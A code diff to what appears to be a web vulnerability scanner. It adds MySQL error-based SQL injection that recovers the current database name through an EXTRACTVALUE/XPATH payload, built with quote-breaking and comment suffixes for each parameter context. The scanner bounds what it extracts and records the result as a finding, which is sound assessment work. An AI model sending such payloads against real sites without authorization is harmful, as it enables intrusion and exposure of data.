@@ -287,6 +287,37 @@ def _error_marker_is_evaluated(
     return True
 
 
+def _mysql_error_database_result_value(
+    observation: ScannerObservation, submitted_value: str,
+) -> str | None:
+    """Extract only a bounded hex scalar carried by a MySQL XPATH expression error."""
+    from html import unescape
+
+    raw_body = observation.body.decode("utf-8", errors="replace")
+    body = unescape(raw_body)
+    if not re.search(r"XPATH syntax error", body, re.I):
+        return None
+    result_body = _strip_reflected_value(body, submitted_value)
+    match = re.search(
+        r"SWARM_ERR_BEGIN:((?:[0-9a-fA-F]{2}){1,64}):SWARM_ERR_END",
+        result_body,
+    )
+    if match is None or len(re.findall(
+        r"SWARM_ERR_BEGIN:((?:[0-9a-fA-F]{2}){1,64}):SWARM_ERR_END",
+        result_body,
+    )) != 1:
+        return None
+    try:
+        value = bytes.fromhex(match.group(1)).decode("utf-8")
+    except (ValueError, UnicodeDecodeError):
+        return None
+    if not value or len(value) > 64 or any(
+        ord(char) < 32 or ord(char) == 127 for char in value
+    ):
+        return None
+    return value
+
+
 def _finding(url: str, parameter: str, title: str, severity: str, confidence: int,
              summary: str, evidence: dict) -> ScannerFinding:
     p = urlsplit(url)
@@ -950,15 +981,56 @@ def assess_get_parameter(url: str, parameter: str, baseline: ScannerObservation,
             "Boolean-based metadata extraction is currently implemented only for the MySQL profile."
         )
 
-    # Keep metadata-channel results separate: Boolean fallback can currently
-    # recover only the current database identifier; schema/table/column
+    error_database_name: str | None = None
+    error_extraction_attempted = False
+    error_extraction_failure = ""
+    if (
+        vendor == "mysql" and union_column_count is None
+        and boolean_database_name is None and error_marker_evaluated
+    ):
+        error_extraction_attempted = True
+        error_expression = (
+            "EXTRACTVALUE(1,CONCAT(0x7e,'SWARM_ERR_BEGIN:',HEX(DATABASE()),':SWARM_ERR_END'))"
+        )
+        if context.context in {"single_quoted_string", "unquoted_token"}:
+            error_payload = selected + "' AND " + error_expression + "-- "
+        elif context.context == "double_quoted_string":
+            error_payload = selected + '" AND ' + error_expression + "-- "
+        else:
+            error_payload = selected + " AND " + error_expression
+        error_values = []
+        for repetition in (1, 2):
+            observed = send(error_payload, "enumeration", repetition)
+            error_values.append(
+                _mysql_error_database_result_value(observed, error_payload)
+            )
+        if error_values[0] is not None and error_values[0] == error_values[1]:
+            error_database_name = error_values[0]
+            enumeration_attempted = True
+            enumeration_confirmed = True
+            enumeration_database = error_database_name
+            findings.append(_finding(
+                url, parameter, "Current database metadata exposed (mysql, error-based)",
+                "info", 80,
+                "A bounded database identifier was recovered from repeatable MySQL XPATH expression errors; no application records were queried.",
+                {"method":"GET","detection":"dbms_database_metadata",
+                 "technique":"error_based_metadata","dbms":"mysql",
+                 "database_name":error_database_name,"payload_values_stored":False},
+            ))
+        else:
+            error_extraction_failure = (
+                "MySQL XPATH errors were observed, but a repeatable, bounded database identifier was not recovered."
+            )
+
+    # Keep metadata-channel results separate: current-database extraction can
+    # use UNION, Boolean, or verified MySQL XPATH errors. Schema/table/column
     # enumeration still requires a verified UNION result shape.
     if union_column_count is None and not enumeration_confirmed:
         enumeration_attempted = boolean_extraction_attempted
         enumeration_confirmed = False
         enumeration_version = None
         enumeration_database = None
-        enumeration_failure = boolean_extraction_failure or (
+        enumeration_failure = boolean_extraction_failure or error_extraction_failure or (
             "Not attempted: injection was detected, but no supported metadata "
             "extraction channel is established. UNION-based extraction is unavailable."
         )
@@ -977,6 +1049,7 @@ def assess_get_parameter(url: str, parameter: str, baseline: ScannerObservation,
         database_name=enumeration_database,
         boolean_metadata_request_budget=(MAX_BOOLEAN_METADATA_REQUESTS if boolean_extraction_attempted else 0),
         boolean_metadata_requests_used=(request_counter[0] if boolean_extraction_attempted else 0),
+        error_metadata_requests_used=(2 if error_extraction_attempted else 0),
     )
 
     if filtered_statuses:
@@ -1047,8 +1120,16 @@ def assess_get_parameter(url: str, parameter: str, baseline: ScannerObservation,
     )
     channel_assessments = [
         channel_assessment(
-            "error", tested=True, supported=False,
-            reason="No error-based metadata extraction adapter is implemented.",
+            "error",
+            tested=error_marker_evaluated or error_extraction_attempted,
+            supported=vendor == "mysql",
+            verification_passed=error_database_name is not None,
+            independent_result=error_database_name is not None,
+            valid_result_count=int(error_database_name is not None),
+            reason=error_extraction_failure or (
+                "MySQL XPATH metadata extraction is unavailable for this response context."
+                if vendor != "mysql" else ""
+            ),
         ),
         channel_assessment(
             "boolean",
